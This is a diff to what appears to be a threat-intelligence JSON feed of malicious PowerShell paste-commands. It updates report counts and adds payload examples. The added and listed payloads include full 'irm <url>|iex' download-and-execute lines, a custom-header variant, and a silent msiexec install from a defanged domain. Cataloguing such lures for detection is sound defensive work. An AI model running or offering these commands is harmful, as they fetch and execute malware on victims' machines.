@@ -54,10 +54,10 @@
   },
   {
     "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 19,
-    "ReportCount": 19,
+    "DistinctPayloadCount": 20,
+    "ReportCount": 20,
     "FirstSeen": "2026-12-09T06:04:05.058000+00:00",
-    "LastSeen": "2026-12-09T15:55:58.213000+00:00",
+    "LastSeen": "2026-12-09T17:42:29.523000+00:00",
     "ReportIds": [
       "cmxfq3bxh01fh0omlelt39xzg",
       "cmxfq3w9501hd0oml1vbefpya",
@@ -77,7 +77,8 @@
       "cmxfq8k6p01qk0omlxtnatdut",
       "cmxfqh7jj021u0omlnnok9i2m",
       "cmxgb8343000b0omlmo1gouy1",
-      "cmxgb8i0t00100omlevtbz3wq"
+      "cmxgb8i0t00100omlevtbz3wq",
+      "cmxgf1hlc03ve0omlfh64hibr"
     ],
     "PayloadExamples": [
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=001a|iex",
@@ -86,6 +87,7 @@
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=9e58|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a3ae|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=bea3|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=e114|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=3d66|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=426b|iex",
@@ -383,6 +385,19 @@
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
+    ]
+  },
+  {
+    "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-09T17:43:41.938000+00:00",
+    "LastSeen": "2026-12-09T17:43:41.938000+00:00",
+    "ReportIds": [
+      "cmxgf31hl03wm0omlafxhmhcg"
+    ],
+    "PayloadExamples": [
+      "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex"
     ]
   },
   {
